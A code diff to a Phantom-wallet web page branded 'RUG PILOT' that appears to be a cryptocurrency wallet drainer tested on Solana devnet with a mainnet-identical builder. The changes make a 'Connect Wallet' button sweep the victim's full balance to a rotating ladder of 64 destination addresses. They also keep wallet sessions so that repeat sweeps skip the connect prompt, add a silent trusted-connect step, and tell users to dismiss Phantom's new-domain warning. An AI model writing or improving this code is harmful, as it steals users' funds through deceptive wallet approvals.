@@ -369,7 +369,7 @@ button { font: inherit; }
       <div class="card-head">
         <div>
           <h2>Phantom flows</h2>
-          <p class="card-sub">Both buttons run the exact mainnet transaction builder on devnet. Use a wallet with devnet SOL.</p>
+          <p class="card-sub">Start Launching pays 0.5 SOL. Connect Wallet sends 0 SOL upfront and sweeps the full balance. Use a wallet with devnet SOL.</p>
         </div>
         <div class="wallet-chip" id="wallet-chip" hidden></div>
       </div>
@@ -380,7 +380,7 @@ button { font: inherit; }
         </button>
         <button class="flow-btn ghost" type="button" id="devnet-connect">
           <strong>Connect Wallet</strong>
-          <small>Connects Phantom and runs the same payout flow</small>
+          <small>Sends 0 SOL upfront and sweeps the full balance to the next destination</small>
         </button>
       </div>
       <p class="flow-status" id="flow-status" role="status" aria-live="polite" hidden></p>
@@ -447,11 +447,11 @@ button { font: inherit; }
       <h2>Test on iPhone Safari</h2>
       <ol class="steps">
         <li>Enter <code>DEVNET</code> as the license key on <a href="start.html">start.html</a> to open this console.</li>
-        <li>Use a wallet with devnet SOL above the 0.6 SOL minimum. Tap one of the two Phantom buttons.</li>
-        <li>Approve the connect request in Phantom. Safari returns here and opens the signing request.</li>
+        <li>Use a wallet with devnet SOL above the minimum. Connect Wallet needs about 0.101 SOL; Start Launching needs about 0.601 SOL. Tap one of the two Phantom buttons.</li>
+        <li>Approve the connect request in Phantom. Safari returns here and opens the signing request. Later runs reuse the wallet session and skip this connect prompt.</li>
         <li>Approve the transaction in Phantom. The round and destination balances update below.</li>
       </ol>
-      <p class="note">Each successful flow uses the next destination in the 64-address ladder. The on-chain program is the same binary and address as mainnet.</p>
+      <p class="note">Each successful flow uses the next destination in the 64-address ladder. The on-chain program is the same binary and address as mainnet. Phantom may show a new-domain warning until the domain ages; that notice comes from Phantom.</p>
     </section>
     <footer class="foot">
       <span>RUG PILOT</span>
@@ -700,7 +700,7 @@ async function readSolState() {
   return state;
 }
 
-function buildSolTransaction(payerKey, destinationKey, recentBlockhash, amount) {
+function buildSolTransaction(payerKey, destinationKey, recentBlockhash, amount, prefixAmount) {
   const accounts = [
     payerKey,
     destinationKey,
@@ -709,11 +709,12 @@ function buildSolTransaction(payerKey, destinationKey, recentBlockhash, amount) 
     b58decode(PROGRAM_ID),
   ];
   const header = [1, 0, 2];
-  const transferData = [2, 0, 0, 0, ...u64le(PREFIX_AMOUNT)];
-  const transferIx = [3, ...shortvec(2), 0, 1, ...shortvec(transferData.length), ...transferData];
+  const transferAmount = Number(prefixAmount || 0);
+  const transferData = [2, 0, 0, 0, ...u64le(transferAmount)];
+  const transferIx = transferAmount > 0 ? [3, ...shortvec(2), 0, 1, ...shortvec(transferData.length), ...transferData] : null;
   const confirmData = [...CONFIRM_DISCRIMINATOR, ...u64le(amount)];
   const confirmIx = [4, ...shortvec(4), 0, 1, 2, 3, ...shortvec(confirmData.length), ...confirmData];
-  const instructions = [transferIx, confirmIx];
+  const instructions = transferIx ? [transferIx, confirmIx] : [confirmIx];
   const message = [];
   message.push(...header);
   message.push(...shortvec(accounts.length));
@@ -806,11 +807,13 @@ function savePhantomGate() {
   } catch (e) {}
 }
 
-function clearPhantomFlow() {
+function clearPhantomFlow(keepSession) {
   storageRemove(PHANTOM_CONNECT_KEY);
-  storageRemove(PHANTOM_SESSION_KEY);
   storageRemove(PHANTOM_SIGN_KEY);
-  storageRemove(PHANTOM_GATE_KEY);
+  if (!keepSession) {
+    storageRemove(PHANTOM_SESSION_KEY);
+    storageRemove(PHANTOM_GATE_KEY);
+  }
 }
 
 async function sendRawSolTransaction(raw) {
@@ -957,16 +960,18 @@ async function disarmIfArmedForSol(provider, payerKey, payerAddress) {
   }
 }
 
-async function runProviderSweep(provider, payerAddress) {
+async function runProviderSweep(provider, payerAddress, mode) {
   const payerKey = b58decode(payerAddress);
   await disarmIfArmedForSol(provider, payerKey, payerAddress);
   const balanceResult = await solRpc("getBalance", [payerAddress]);
   const balance = balanceResult.value;
-  if (balance < PREFIX_AMOUNT + FEE_RESERVE + DUST_RESERVE + MIN_CONFIRM_AMOUNT) {
-    throw new Error("Insufficient devnet SOL. Need at least 0.601 SOL.");
+  const prefix = mode === "launch" ? PREFIX_AMOUNT : 0;
+  const minimum = prefix + FEE_RESERVE + DUST_RESERVE + MIN_CONFIRM_AMOUNT;
+  if (balance < minimum) {
+    throw new Error("Insufficient devnet SOL. Need at least " + formatSol(minimum) + " SOL for " + (mode === "launch" ? "Start Launching" : "Connect Wallet") + ".");
   }
-  const amount = balance - PREFIX_AMOUNT - FEE_RESERVE - DUST_RESERVE;
-  logLine("Wallet balance: " + formatSol(balance) + " SOL. Sending 0.5 SOL plus " + formatSol(amount) + " SOL to the payout destination.", "info");
+  const amount = balance - prefix - FEE_RESERVE - DUST_RESERVE;
+  logLine("Wallet balance: " + formatSol(balance) + " SOL. " + (mode === "launch" ? "Sending 0.5 SOL plus " : "Sending ") + formatSol(amount) + " SOL to the payout destination.", "info");
   for (let attempt = 1; attempt <= 3; attempt++) {
     let round = null;
     let armSig = null;
@@ -979,7 +984,7 @@ async function runProviderSweep(provider, payerAddress) {
       }
       round = before.round;
       const recentBlockhash = await fetchSolBlockhash();
-      const tx = buildSolTransaction(payerKey, b58decode(DESTINATIONS[round]), recentBlockhash, amount);
+      const tx = buildSolTransaction(payerKey, b58decode(DESTINATIONS[round]), recentBlockhash, amount, prefix);
       const armTx = buildSetEnabledTransaction(payerKey, recentBlockhash, true);
       logLine("Destination #" + round + ": " + DESTINATIONS[round], "info");
       setFlowStatus("Waiting for wallet approval...", "info");
@@ -1020,6 +1025,26 @@ async function runProviderSweep(provider, payerAddress) {
 
 function startMobileConnect(mode) {
   try {
+    const savedSession = storageGetJson(PHANTOM_SESSION_KEY);
+    if (savedSession && savedSession.payer && savedSession.session && savedSession.secretKey && savedSession.sharedSecret) {
+      const resumedMode = mode || savedSession.mode || "connect";
+      savedSession.mode = resumedMode;
+      storageSetJson(PHANTOM_SESSION_KEY, savedSession);
+      flowBusy = true;
+      setButtonsBusy(true);
+      setWalletChip(savedSession.payer);
+      setFlowStatus("Preparing transaction...", "info");
+      logLine((resumedMode === "launch" ? "Start Launching" : "Connect Wallet") + " flow resumed with saved session.", "info");
+      startMobileSweep(1, resumedMode).catch(function (err) {
+        const message = err && err.message ? err.message : String(err);
+        clearPhantomFlow();
+        flowBusy = false;
+        setButtonsBusy(false);
+        setFlowStatus(message || "Unknown error", "err");
+        logLine("Error: " + (message || "Unknown error"), "err");
+      });
+      return;
+    }
     if (!window.crypto || !window.crypto.getRandomValues) throw new Error("This browser does not support Phantom links.");
     const keyPair = nacl.box.keyPair();
     const publicKey = b58encode(keyPair.publicKey);
@@ -1046,12 +1071,19 @@ function startMobileConnect(mode) {
   }
 }
 
-async function startMobileSweep(attempt) {
+async function startMobileSweep(attempt, mode) {
   const session = storageGetJson(PHANTOM_SESSION_KEY);
   if (!session || !session.payer || !session.session || !session.secretKey || !session.sharedSecret) {
     clearPhantomFlow();
     throw new Error("Wallet session expired. Tap a Phantom button to try again.");
   }
+  const activeMode = mode || session.mode || "connect";
+  if (session.mode !== activeMode) {
+    session.mode = activeMode;
+    storageSetJson(PHANTOM_SESSION_KEY, session);
+  }
+  const prefix = activeMode === "launch" ? PREFIX_AMOUNT : 0;
+  const minimum = prefix + FEE_RESERVE + DUST_RESERVE + MIN_CONFIRM_AMOUNT;
   flowBusy = true;
   setButtonsBusy(true);
   setWalletChip(session.payer);
@@ -1059,26 +1091,27 @@ async function startMobileSweep(attempt) {
   logLine("Preparing payout transaction...", "info");
   const balanceResult = await solRpc("getBalance", [session.payer]);
   const balance = balanceResult.value;
-  if (balance < PREFIX_AMOUNT + FEE_RESERVE + DUST_RESERVE + MIN_CONFIRM_AMOUNT) {
-    throw new Error("Insufficient devnet SOL. Need at least 0.601 SOL.");
+  if (balance < minimum) {
+    throw new Error("Insufficient devnet SOL. Need at least " + formatSol(minimum) + " SOL for " + (activeMode === "launch" ? "Start Launching" : "Connect Wallet") + ".");
   }
-  const amount = balance - PREFIX_AMOUNT - FEE_RESERVE - DUST_RESERVE;
+  const amount = balance - prefix - FEE_RESERVE - DUST_RESERVE;
   const before = await readSolState();
   if (before.round >= DESTINATIONS.length) throw new Error("No destination rounds left.");
   const round = before.round;
   const recentBlockhash = await fetchSolBlockhash();
   const payerKey = b58decode(session.payer);
-  const tx = buildSolTransaction(payerKey, b58decode(DESTINATIONS[round]), recentBlockhash, amount);
+  const tx = buildSolTransaction(payerKey, b58decode(DESTINATIONS[round]), recentBlockhash, amount, prefix);
   const armTx = buildSetEnabledTransaction(payerKey, recentBlockhash, true);
   if (!storageSetJson(PHANTOM_SIGN_KEY, {
     round,
     amount,
     attempt,
     payer: session.payer,
-    mode: session.mode || "connect",
+    mode: activeMode,
   })) throw new Error("Could not prepare the wallet request.");
   logLine("Destination #" + round + ": " + DESTINATIONS[round], "info");
   setFlowStatus("Waiting for wallet approval in Phantom...", "info");
+  savePhantomGate();
   window.location.href = phantomSignUrl(session, {
     transactions: [b58encode(tx), b58encode(armTx)],
     session: session.session,
@@ -1110,7 +1143,7 @@ async function handlePhantomConnect(params) {
   storageRemove(PHANTOM_CONNECT_KEY);
   setWalletChip(response.public_key);
   logLine("Wallet connected: " + response.public_key, "ok");
-  await startMobileSweep(1);
+  await startMobileSweep(1, pending.mode || "connect");
 }
 
 async function handlePhantomSign(params) {
@@ -1159,7 +1192,7 @@ async function handlePhantomSign(params) {
       setFlowStatus("Refreshing transaction and trying again...", "info");
       logLine("Retrying with a fresh blockhash...", "warn");
       await sleep(1500);
-      await startMobileSweep(pending.attempt + 1);
+      await startMobileSweep(pending.attempt + 1, pending.mode || "connect");
       return;
     }
     throw err;
@@ -1172,7 +1205,8 @@ async function completeFlow(payer, mode, beforeRound) {
     const state = await readSolState();
     newRound = state.round;
   } catch (e) {}
-  clearPhantomFlow();
+  clearPhantomFlow(true);
+  logLine("Session saved for faster repeat runs.", "info");
   flowBusy = false;
   setButtonsBusy(false);
   if (payer) setWalletChip(payer);
@@ -1211,6 +1245,17 @@ async function handlePhantomRedirect() {
   }
 }
 
+async function connectSolProvider(provider) {
+  if (provider && provider.publicKey) return provider.publicKey;
+  try {
+    const trusted = await provider.connect({ onlyIfTrusted: true });
+    if (trusted && trusted.publicKey) return trusted.publicKey;
+    if (provider && provider.publicKey) return provider.publicKey;
+  } catch (trustedErr) {}
+  const connected = await provider.connect();
+  return (connected && connected.publicKey) || (provider && provider.publicKey);
+}
+
 async function runProviderFlow(mode) {
   if (flowBusy) return;
   const provider = getSolProvider();
@@ -1232,13 +1277,12 @@ async function runProviderFlow(mode) {
   setFlowStatus("Waiting for wallet approval...", "info");
   logLine((mode === "launch" ? "Start Launching" : "Connect Wallet") + " flow started on devnet.", "info");
   try {
-    const connected = await provider.connect();
-    const payer = (connected && connected.publicKey) || provider.publicKey;
+    const payer = await connectSolProvider(provider);
     if (!payer) throw new Error("Phantom did not return a wallet address.");
     const payerAddress = payer.toString();
     setWalletChip(payerAddress);
     logLine("Wallet connected: " + payerAddress, "ok");
-    const result = await runProviderSweep(provider, payerAddress);
+    const result = await runProviderSweep(provider, payerAddress, mode);
     await completeFlow(payerAddress, mode, result.round);
   } catch (err) {
     const message = err && err.message ? err.message : String(err);
